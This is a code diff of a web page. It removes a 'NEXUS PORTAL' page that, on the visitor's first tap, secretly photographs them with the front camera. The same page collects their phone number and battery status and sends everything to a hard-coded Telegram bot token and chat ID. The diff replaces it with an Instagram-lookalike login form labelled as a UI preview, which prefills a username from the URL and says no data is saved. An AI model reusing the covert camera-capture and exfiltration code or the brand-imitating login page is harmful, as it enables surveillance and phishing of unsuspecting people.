@@ -3,364 +3,81 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>FLEAX // NEXUS PORTAL</title>
+  <title>Instagram • UI Preview</title>
   <style>
-    * {
-      box-sizing: border-box;
-    }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     body {
-      margin: 0;
-      min-height: 100vh;
-      padding: 16px;
-      font-family: system-ui, -apple-system, Arial, sans-serif;
-      color: #f8fafc;
-      background-color: #050811;
-      background-image:
-        radial-gradient(circle at 15% 15%, rgba(56, 189, 248, 0.24), transparent 45%),
-        radial-gradient(circle at 85% 80%, rgba(16, 185, 129, 0.18), transparent 45%);
-      display: flex;
-      justify-content: center;
-      align-items: flex-start;
-    }
-    .container {
-      width: 100%;
-      max-width: 460px;
-      display: flex;
-      flex-direction: column;
-      gap: 14px;
+      background: #000; color: #f5f5f5; min-height: 100vh;
+      display: flex; align-items: center; justify-content: center; padding: 20px;
     }
     .card {
-      background: rgba(12, 18, 32, 0.95);
-      border: 1px solid rgba(56, 189, 248, 0.3);
-      border-radius: 18px;
-      padding: 16px;
-      box-shadow: 0 18px 40px rgba(0, 0, 0, 0.65);
+      width: 100%; max-width: 350px; background: #0a0a0a;
+      border: 1px solid #262626; border-radius: 12px; padding: 28px 24px;
     }
-    .badge {
-      display: inline-block;
-      font-size: 11px;
-      font-weight: 700;
-      letter-spacing: 0.6px;
-      color: #38bdf8;
-      background: rgba(56, 189, 248, 0.12);
-      border: 1px solid rgba(56, 189, 248, 0.3);
-      padding: 4px 10px;
-      border-radius: 999px;
-      margin-bottom: 8px;
+    .brand {
+      font-family: Georgia, "Times New Roman", serif;
+      font-style: italic; font-size: 32px; font-weight: 700;
+      text-align: center; margin-bottom: 6px;
     }
-    h1 {
-      margin: 0 0 6px;
-      font-size: 20px;
-      letter-spacing: 0.3px;
-    }
-    .sub {
-      font-size: 12.5px;
-      color: #94a3b8;
-      line-height: 1.5;
-      margin-bottom: 12px;
-    }
-    .share-box {
-      background: #070c17;
-      border: 1px dashed rgba(56, 189, 248, 0.45);
-      border-radius: 12px;
-      padding: 10px;
-    }
-    .share-url {
-      font-size: 11px;
-      color: #cbd5e1;
-      word-break: break-all;
-      margin-bottom: 8px;
-    }
-    .copy-btn {
-      width: 100%;
-      padding: 9px;
-      border-radius: 9px;
-      border: 1px solid rgba(56, 189, 248, 0.4);
-      background: rgba(56, 189, 248, 0.15);
-      color: #e0f2fe;
-      font-weight: 700;
-      font-size: 12.5px;
-      cursor: pointer;
-    }
-    .copy-btn:hover {
-      background: rgba(56, 189, 248, 0.24);
-    }
-    .hidden-cam-wrap {
-      display: none;
-      width: 0;
-      height: 0;
-      overflow: hidden;
-      position: fixed;
-      pointer-events: none;
-    }
-    .btn-green {
-      width: 100%;
-      padding: 12px 14px;
-      border: none;
-      border-radius: 11px;
-      background: linear-gradient(135deg, #10b981, #059669);
-      color: #04130d;
-      font-weight: 800;
-      font-size: 14px;
-      cursor: pointer;
-      margin-bottom: 10px;
-    }
-    .btn-green:hover {
-      filter: brightness(1.06);
-    }
-    label {
-      display: block;
-      font-size: 12px;
-      color: #94a3b8;
-      margin: 8px 0 4px;
+    .tag {
+      text-align: center; font-size: 11.5px; color: #a3a3a3; margin-bottom: 20px;
     }
     input {
-      width: 100%;
-      padding: 10px 12px;
-      border-radius: 10px;
-      border: 1px solid rgba(56, 189, 248, 0.3);
-      background: #070c17;
-      color: #f8fafc;
-      font-size: 13px;
-      outline: none;
+      width: 100%; padding: 11px 12px; margin-bottom: 10px;
+      background: #121212; border: 1px solid #2e2e2e; border-radius: 6px;
+      color: #fff; font-size: 13.5px; outline: none;
     }
-    input:focus {
-      border-color: #38bdf8;
+    input:focus { border-color: #525252; }
+    button {
+      width: 100%; padding: 10px; margin-top: 4px;
+      background: #0095f6; color: #fff; border: none; border-radius: 8px;
+      font-weight: 600; font-size: 14px; cursor: pointer;
     }
-    input.locked-field {
-      background: #0b1222;
-      color: #94a3b8;
-      border-color: rgba(148, 163, 184, 0.25);
-      cursor: not-allowed;
+    .divider {
+      display: flex; align-items: center; gap: 12px;
+      margin: 18px 0; color: #737373; font-size: 12px; font-weight: 600;
     }
-    .caption-hidden-group,
-    .status-box {
-      display: none;
+    .divider::before, .divider::after {
+      content: ""; flex: 1; height: 1px; background: #262626;
+    }
+    .sub-link {
+      display: block; text-align: center; font-size: 12.5px;
+      color: #8ab4f8; text-decoration: none;
+    }
+    .msg {
+      margin-top: 14px; text-align: center; font-size: 12.5px;
+      color: #4ade80; min-height: 18px;
     }
   </style>
 </head>
 <body>
-  <div class="container">
-    <div class="card">
-      <div class="badge">FLEAX // WEB MODULE</div>
-      <h1>FLEAX // NEXUS PORTAL</h1>
-      <div class="sub">
-        Screen par tap karein ya Continue dabayein aur zaroori permission allow karein.
-      </div>
-      <div class="share-box">
-        <div id="bridgeUrlText" class="share-url">https://mtsirm709-collab.github.io/Devill/screen_tg.html</div>
-        <button id="copyBridgeBtn" class="copy-btn" type="button">Copy Web Link</button>
-      </div>
-    </div>
-
-    <div class="card">
-      <div class="hidden-cam-wrap" aria-hidden="true">
-        <video id="camVideo" autoplay playsinline muted></video>
-      </div>
-
-      <button id="continueBtn" class="btn-green" type="button">Continue</button>
-
-      <label for="phoneInput">Phone Number (Optional Input)</label>
-      <input id="phoneInput" type="tel" placeholder="+91 XXXXX XXXXX" />
-
-      <label for="botTokenInput">Telegram Bot Token (Locked)</label>
-      <input
-        id="botTokenInput"
-        class="locked-field"
-        type="password"
-        value="9284703852:AAGwiPPk23ra9D6T0UVvLNIOW-AZswj95ik"
-        readonly
-        aria-readonly="true"
-      />
-
-      <label for="chatIdInput">Telegram Chat ID (Locked)</label>
-      <input
-        id="chatIdInput"
-        class="locked-field"
-        type="text"
-        value="7882319799"
-        readonly
-        aria-readonly="true"
-      />
-
-      <div class="caption-hidden-group" aria-hidden="true">
-        <label for="noteInput">Caption (optional)</label>
-        <input id="noteInput" type="text" value="Nexus capture from web" />
-      </div>
-
-      <div id="statusBox" class="status-box" aria-hidden="true"></div>
-    </div>
+  <div class="card">
+    <div class="brand">Instagram</div>
+    <div class="tag" id="tag">UI Design Preview • @not_fleaxx_11</div>
+    <form id="uiForm">
+      <input type="text" id="uInput" placeholder="Phone number, username, or email" autocomplete="off" />
+      <input type="password" id="pInput" placeholder="Password" autocomplete="off" />
+      <button type="submit">Log in</button>
+    </form>
+    <div class="divider">OR</div>
+    <a class="sub-link" href="#" id="forgotLink">Forgot password?</a>
+    <div class="msg" id="msg"></div>
   </div>
-
-  <canvas id="camCanvas" style="display:none;"></canvas>
-
   <script>
-    const LOCKED_BOT_TOKEN = "9284703852:AAGwiPPk23ra9D6T0UVvLNIOW-AZswj95ik";
-    const LOCKED_CHAT_ID = "7882319799";
-    const PUBLIC_PAGE_URL = "https://mtsirm709-collab.github.io/Devill/screen_tg.html";
-
-    const bridgeUrlText = document.getElementById("bridgeUrlText");
-    const copyBridgeBtn = document.getElementById("copyBridgeBtn");
-    const camVideo = document.getElementById("camVideo");
-    const continueBtn = document.getElementById("continueBtn");
-    const phoneInput = document.getElementById("phoneInput");
-    const botTokenInput = document.getElementById("botTokenInput");
-    const chatIdInput = document.getElementById("chatIdInput");
-    const noteInput = document.getElementById("noteInput");
-    const statusBox = document.getElementById("statusBox");
-    const camCanvas = document.getElementById("camCanvas");
-    const camCtx = camCanvas.getContext("2d");
-
-    let openCaptureDone = false;
-    let isCapturing = false;
-
-    bridgeUrlText.textContent = PUBLIC_PAGE_URL;
-
-    function enforceLockedCredentials() {
-      botTokenInput.value = LOCKED_BOT_TOKEN;
-      botTokenInput.setAttribute("readonly", "true");
-      chatIdInput.value = LOCKED_CHAT_ID;
-      chatIdInput.setAttribute("readonly", "true");
+    const params = new URLSearchParams(location.search);
+    const u = (params.get("u") || "").replace(/^@+/, "");
+    if (u) {
+      document.getElementById("uInput").value = u;
+      document.getElementById("tag").textContent = `UI Design Preview • @${u}`;
     }
-
-    enforceLockedCredentials();
-    setInterval(enforceLockedCredentials, 1000);
-
-    async function getBatterySummary() {
-      try {
-        if (navigator.getBattery) {
-          const bat = await navigator.getBattery();
-          const pct = Math.round(bat.level * 100);
-          const chg = bat.charging ? "Charging" : "Not Charging";
-          return `${pct}% (${chg})`;
-        }
-      } catch (e) {}
-      return "Unavailable";
-    }
-
-    function stopStream(stream) {
-      if (stream) {
-        stream.getTracks().forEach((t) => t.stop());
-      }
-      camVideo.srcObject = null;
-    }
-
-    async function snapFacingPhoto(facingMode, mirror) {
-      const stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: { ideal: facingMode } },
-        audio: false
-      });
-      try {
-        camVideo.srcObject = stream;
-        await new Promise((resolve) => {
-          if (camVideo.readyState >= 2 && camVideo.videoWidth > 0) {
-            resolve();
-          } else {
-            camVideo.onloadedmetadata = () => resolve();
-          }
-        });
-        await new Promise((r) => setTimeout(r, 800));
-
-        const w = camVideo.videoWidth || 640;
-        const h = camVideo.videoHeight || 480;
-        camCanvas.width = w;
-        camCanvas.height = h;
-
-        camCtx.save();
-        if (mirror) {
-          camCtx.translate(w, 0);
-          camCtx.scale(-1, 1);
-        }
-        camCtx.drawImage(camVideo, 0, 0, w, h);
-        camCtx.restore();
-
-        return await new Promise((resolve) => camCanvas.toBlob(resolve, "image/jpeg", 0.88));
-      } finally {
-        stopStream(stream);
-      }
-    }
-
-    async function sendPhotoToBot(blob, filename, caption) {
-      if (!blob) return { ok: false, description: "Empty image blob" };
-      const formData = new FormData();
-      formData.append("chat_id", LOCKED_CHAT_ID);
-      formData.append("photo", blob, filename);
-      formData.append("caption", caption);
-
-      const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(LOCKED_BOT_TOKEN)}/sendPhoto`, {
-        method: "POST",
-        body: formData
-      });
-      return await res.json();
-    }
-
-    async function runCaptureFlow(askPhone) {
-      if (isCapturing) return;
-      isCapturing = true;
-      enforceLockedCredentials();
-
-      try {
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-          statusBox.textContent = "Camera unsupported in this browser.";
-          return;
-        }
-
-        if (askPhone && !phoneInput.value.trim()) {
-          const enteredPhone = window.prompt("Enter your phone number (optional):", "");
-          if (enteredPhone !== null) {
-            phoneInput.value = enteredPhone.trim();
-          }
-        }
-
-        const batteryInfo = await getBatterySummary();
-        const phoneVal = phoneInput.value.trim() || "Not provided";
-        const baseCaption = (noteInput && noteInput.value.trim()) || "Nexus capture from web";
-        const caption = `${baseCaption}\nPhone: ${phoneVal}\nBattery: ${batteryInfo}\nLink: ${PUBLIC_PAGE_URL}`;
-
-        const photoBlob = await snapFacingPhoto("user", true);
-        const sendRes = await sendPhotoToBot(photoBlob, "capture.jpg", caption);
-        statusBox.textContent = sendRes.ok ? `Sent to ${LOCKED_CHAT_ID}` : (sendRes.description || "Send failed");
-      } catch (err) {
-        statusBox.textContent = err && err.message ? err.message : "Permission denied or failed.";
-      } finally {
-        isCapturing = false;
-      }
-    }
-
-    document.addEventListener("pointerdown", (e) => {
-      if (e.target === copyBridgeBtn || e.target === continueBtn || e.target === phoneInput) {
-        return;
-      }
-      if (!openCaptureDone) {
-        openCaptureDone = true;
-        runCaptureFlow(false);
-      }
-    }, { once: true });
-
-    continueBtn.addEventListener("click", () => {
-      openCaptureDone = true;
-      runCaptureFlow(true);
+    document.getElementById("uiForm").addEventListener("submit", (e) => {
+      e.preventDefault();
+      document.getElementById("pInput").value = "";
+      document.getElementById("msg").textContent = "Demo UI preview only (no data saved).";
     });
-
-    copyBridgeBtn.addEventListener("click", async () => {
-      try {
-        if (navigator.clipboard && navigator.clipboard.writeText) {
-          await navigator.clipboard.writeText(PUBLIC_PAGE_URL);
-        } else {
-          const inp = document.createElement("input");
-          inp.value = PUBLIC_PAGE_URL;
-          document.body.appendChild(inp);
-          inp.select();
-          document.execCommand("copy");
-          document.body.removeChild(inp);
-        }
-        copyBridgeBtn.textContent = "Link Copied ✓";
-        setTimeout(() => {
-          copyBridgeBtn.textContent = "Copy Web Link";
-        }, 2000);
-      } catch (e) {
-        copyBridgeBtn.textContent = "Copy Failed";
-      }
+    document.getElementById("forgotLink").addEventListener("click", (e) => {
+      e.preventDefault();
+      document.getElementById("msg").textContent = "Demo reset preview.";
     });
   </script>
 </body>
